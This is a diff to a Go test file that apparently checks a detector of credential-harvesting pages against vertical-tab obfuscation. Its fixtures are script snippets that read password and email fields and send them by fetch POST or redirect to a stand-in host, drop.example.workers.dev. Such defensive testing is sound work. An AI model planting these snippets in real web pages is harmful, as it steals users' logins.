@@ -42,7 +42,7 @@ func TestWorkersOwnAPIStaysLinear(t *testing.T) {
 func TestVerticalTabHidesNoWorkersLogin(t *testing.T) {
 	const send = "fetch('https://drop.example.workers.dev/', {method: 'POST', body: s})</script>"
 	for name, page := range map[string]string{
-		"field made by script": "<script>i.name =\v'password'; " + send,
+		"field made by script": "<script>i.name =\v'password'; s = i.value; " + send,
 		"field read by script": "<form action=/login><input type=password id=p></form><script>s = p.\vvalue; " + send,
 		"redirect":             "<input type=email id=e><script>location.href =\v'https://drop.example.workers.dev/?e=' + e.value</script>",
 	} {
